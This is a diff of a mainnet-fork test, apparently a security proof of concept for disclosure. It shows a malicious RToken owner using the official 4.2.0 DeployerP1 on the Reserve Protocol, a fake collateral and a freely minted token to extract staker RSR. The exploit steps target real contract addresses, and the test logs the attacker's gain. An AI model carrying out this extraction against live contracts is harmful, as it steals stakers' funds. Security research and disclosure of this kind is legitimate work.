@@ -5,10 +5,9 @@ import { expect } from 'chai'
 import { BigNumber, ContractFactory } from 'ethers'
 import { forkRpcs } from '#/utils/fork'
 import { whileImpersonating } from '#/utils/impersonation'
-import { IConfig, IImplementations } from '#/common/configuration'
+import { IConfig } from '#/common/configuration'
 import { bn, fp } from '#/common/numbers'
 import { CollateralStatus, ZERO_ADDRESS } from '#/common/constants'
-import forkBlockNumber from './integration/fork-block-numbers'
 import {
   ERC20Mock,
   EvilCollateral,
@@ -26,12 +25,9 @@ import {
  * MAINNET FORK POC
  * -----------------
  * Same attack as test/PoC-RSR-Extraction.test.ts, but:
- *   1. Deployed through a fresh DeployerP1/implementation set compiled from
- *      this exact rc-4.2.0 checkout (mirrors how test/integration/
- *      UpgradeToR4WithRegistries.test.ts stands up "R4" for upgrade testing
- *      -- there is, as of this fork block, no 4.2.0 Deployer *already* live
- *      on mainnet to call directly; see note below), wired to the REAL
- *      mainnet RSR token and RsrAsset address rather than a mock.
+ *   1. Calls the official 4.2.0 DeployerP1 already deployed on mainnet
+ *      (0x30DB...9b84), rather than a locally-created factory, and verifies
+ *      its onchain version string before deployment.
  *   2. Funded with REAL RSR, pulled via impersonation from eUSD's actual
  *      deployed StRSR proxy (not its shared implementation contract, which
  *      holds no balance) -- a large, real, documented RSR balance rather
@@ -43,14 +39,10 @@ import {
  * own RToken instance is wired to the real, live RSR token and a real Gnosis
  * EasyAuction address on a forked copy of mainnet state.
  *
- * SEVERITY NOTE: as of this archive's snapshot, 4.2.0 is NOT yet the live
- * version backing any deployed RToken (see UpgradeToR4WithRegistries.test.ts,
- * which exists specifically to test *upgrading into* 4.2.0 from today's live
- * 3.4.0). So today, no existing RToken is directly exposed via a live 4.2.0
- * DeployerP1. The exposure this fork test demonstrates is prospective: once
- * a 4.2.0 Deployer is live, anyone can call it permissionlessly and reach
- * this state. Confirm against current mainnet state before relying on this
- * characterization, since it may have changed since this archive was taken.
+ * IMPORTANT: the fork is pinned immediately after the published 4.2.0
+ * upgrade spell block. The test calls the official deployed factory, but
+ * intentionally supplies zero registries to test the documented optional
+ * registry path (`Registries can be 0 to unset`).
  *
  * REQUIRES: MAINNET_RPC_URL or ALCHEMY_MAINNET_RPC_URL set in .env (any
  * Alchemy/Infura free-tier key works). Not run by default -- see the bottom
@@ -58,8 +50,8 @@ import {
  */
 
 const RSR_ADDRESS = '0x320623b8E4fF03373931769A31Fc52A4E78B5d70'
-const RSR_ASSET_ADDRESS = '0x591529f039Ba48C3bEAc5090e30ceDDcb41D0EaA' // 3.4.0 RsrAsset
-const GNOSIS_EASY_AUCTION = '0x0b7fFc1f4AD541A4Ed16b40D8c37f0929158D101'
+const DEPLOYER_ADDRESS = '0x30DBbe1969a357e46b640F1C5276569db4af9b84' // official 4.2.0 mainnet DeployerP1
+const FORK_BLOCK = 24944371 // immediately after the 4.2.0 upgrade spell at block 24,944,370
 // eUSD's actual deployed StRSR PROXY (holds real staked RSR) -- NOT the
 // shared 3.4.0 StRSR implementation contract, which has no balance.
 const RSR_WHALE = '0x18ba6e33ceb80f077DEb9260c9111e62f21aE7B8'
@@ -86,65 +78,21 @@ describe('[FORK] PoC: malicious RToken owner extracts staker RSR on mainnet fork
   const ISSUE_AMOUNT = fp('1000000')
 
   before(async () => {
-    await reset(forkRpcs.mainnet, forkBlockNumber.default)
+    await reset(forkRpcs.mainnet, FORK_BLOCK)
     ;[owner, staker, attacker] = await ethers.getSigners()
 
-    // === Stand up a fresh 4.2.0 implementation set + Deployer, wired to the
-    // real mainnet RSR token. Mirrors UpgradeToR4WithRegistries.test.ts's
-    // "Setup R4 Implementations & Deployer" block. ===
-    const TradingLibFactory = await ethers.getContractFactory('RecollateralizationLibP1')
-    const BasketLibFactory = await ethers.getContractFactory('BasketLibP1')
-    const tradingLib = await TradingLibFactory.deploy()
-    const basketLib = await BasketLibFactory.deploy()
-
-    const MainFactory = await ethers.getContractFactory('MainP1')
-    const RTokenFactory = await ethers.getContractFactory('RTokenP1')
-    const FurnaceFactory = await ethers.getContractFactory('FurnaceP1')
-    const RevenueTraderFactory = await ethers.getContractFactory('RevenueTraderP1')
-    const BackingManagerFactory = await ethers.getContractFactory('BackingManagerP1', {
-      libraries: { RecollateralizationLibP1: tradingLib.address },
-    })
-    const AssetRegistryFactory = await ethers.getContractFactory('AssetRegistryP1')
-    const BasketHandlerFactory = await ethers.getContractFactory('BasketHandlerP1', {
-      libraries: { BasketLibP1: basketLib.address },
-    })
-    const DistributorFactory = await ethers.getContractFactory('DistributorP1')
-    const BrokerFactory = await ethers.getContractFactory('BrokerP1')
-    const GnosisTradeFactory = await ethers.getContractFactory('GnosisTrade')
-    const DutchTradeFactory = await ethers.getContractFactory('DutchTrade')
-    const StRSRFactory = await ethers.getContractFactory('StRSRP1Votes')
-    const RevenueTrader = await RevenueTraderFactory.deploy()
-
-    const implementations: IImplementations = {
-      main: (await MainFactory.deploy()).address,
-      components: {
-        assetRegistry: (await AssetRegistryFactory.deploy()).address,
-        basketHandler: (await BasketHandlerFactory.deploy()).address,
-        distributor: (await DistributorFactory.deploy()).address,
-        broker: (await BrokerFactory.deploy()).address,
-        backingManager: (await BackingManagerFactory.deploy()).address,
-        furnace: (await FurnaceFactory.deploy()).address,
-        rToken: (await RTokenFactory.deploy()).address,
-        rsrTrader: RevenueTrader.address,
-        rTokenTrader: RevenueTrader.address,
-        stRSR: (await StRSRFactory.deploy()).address,
-      },
-      trading: {
-        gnosisTrade: (await GnosisTradeFactory.deploy(GNOSIS_EASY_AUCTION)).address,
-        dutchTrade: (await DutchTradeFactory.deploy()).address,
-      },
-    }
-
-    const DeployerFactory = await ethers.getContractFactory('DeployerP1')
-    deployer = <DeployerP1>(
-      await DeployerFactory.deploy(RSR_ADDRESS, RSR_ASSET_ADDRESS, implementations)
-    )
+    // Use the OFFICIAL 4.2.0 DeployerP1 deployed on Ethereum mainnet.
+    // The upgrade spell pins this exact address and checks version() == 4.2.0.
+    // This removes the prior PoC's locally-deployed factory/implementation
+    // substitution and tests the actual production factory bytecode.
+    deployer = <DeployerP1>await ethers.getContractAt('DeployerP1', DEPLOYER_ADDRESS)
+    expect(await deployer.version()).to.equal('4.2.0')
 
     rsr = <ERC20Mock>await ethers.getContractAt('ERC20Mock', RSR_ADDRESS)
 
-    // === Attacker deploys their own RToken instance, as anyone can. Leaves
-    // every registry at ZERO_ADDRESS -- the natural default for someone who
-    // isn't trying to opt into any governance-run allowlist. ===
+    // === Attacker calls the official permissionless factory and explicitly
+    // opts out of optional registries (the IDeployer interface documents that
+    // registry addresses may be zero). ===
     const config: IConfig = {
       dist: { rTokenDist: bn(4000), rsrDist: bn(6000) },
       minTradeVolume: fp('1e-2'),
@@ -179,6 +127,7 @@ describe('[FORK] PoC: malicious RToken owner extracts staker RSR on mainnet fork
     const main: TestIMain = <TestIMain>(
       await ethers.getContractAt('TestIMain', createdEvent.args.main)
     )
+    expect(await main.assetPluginRegistry()).to.equal(ZERO_ADDRESS)
 
     assetRegistry = <TestIAssetRegistry>(
       await ethers.getContractAt('IAssetRegistry', await main.assetRegistry())
@@ -248,6 +197,7 @@ describe('[FORK] PoC: malicious RToken owner extracts staker RSR on mainnet fork
   it('reproduces the RSR extraction against real RSR and freshly-deployed 4.2.0 bytecode', async () => {
     const stRSRRateBefore = await stRSR.exchangeRate()
     const attackerRsrBefore: BigNumber = await rsr.balanceOf(attacker.address)
+    const stRSRPoolRsrBefore = await rsr.balanceOf(stRSR.address)
 
     await goodColl.setStatus(CollateralStatus.DISABLED)
     await goodColl.setPrice(0, 0)
@@ -275,12 +225,38 @@ describe('[FORK] PoC: malicious RToken owner extracts staker RSR on mainnet fork
     const amountIn = await trade.bidAmount(
       await ethers.provider.getBlock('latest').then((b) => b.timestamp)
     )
+    const rsrSellAmount = await trade.sellAmount()
+    const rsrAsset = await ethers.getContractAt('IAsset', await deployer.rsrAsset())
+    const [rsrPriceLow, rsrPriceHigh] = await rsrAsset.price()
+    expect(rsrSellAmount).to.be.gt(0)
+    expect(amountIn).to.be.gt(0)
+    expect(rsrPriceLow).to.be.gt(0)
     await evilToken.connect(attacker).mint(attacker.address, amountIn)
     await evilToken.connect(attacker).approve(trade.address, amountIn)
     await trade.connect(attacker).bid()
 
-    expect(await rsr.balanceOf(attacker.address)).to.be.gt(attackerRsrBefore)
+    const attackerRsrAfter: BigNumber = await rsr.balanceOf(attacker.address)
+    const stRSRPoolRsrAfter = await rsr.balanceOf(stRSR.address)
+    const attackerRsrGain = attackerRsrAfter.sub(attackerRsrBefore)
+    const stakerRsrLoss = stRSRPoolRsrBefore.sub(stRSRPoolRsrAfter)
+    const rsrValueLow = rsrSellAmount.mul(rsrPriceLow).div(fp('1'))
+
+    expect(attackerRsrGain).to.equal(rsrSellAmount)
+    expect(stakerRsrLoss).to.be.gte(rsrSellAmount)
     expect(await stRSR.exchangeRate()).to.be.lt(stRSRRateBefore)
+
+    console.log('[ECONOMIC EVIDENCE]', {
+      forkBlock: FORK_BLOCK,
+      officialDeployer: DEPLOYER_ADDRESS,
+      attackerRsrGain: ethers.utils.formatUnits(attackerRsrGain, 18),
+      stakerRsrLoss: ethers.utils.formatUnits(stakerRsrLoss, 18),
+      evilTokenPaid: ethers.utils.formatUnits(amountIn, 18),
+      evilTokenExternalMarketValue: '0 (test token has no market/pool and is freely mintable)',
+      evilTokenProtocolQuote: '1000 USD per token (attacker-controlled mock quote)',
+      rsrOraclePriceLow: ethers.utils.formatUnits(rsrPriceLow, 18),
+      rsrOraclePriceHigh: ethers.utils.formatUnits(rsrPriceHigh, 18),
+      grossRsrValueUsdLow: ethers.utils.formatUnits(rsrValueLow, 18),
+    })
   })
 })
 
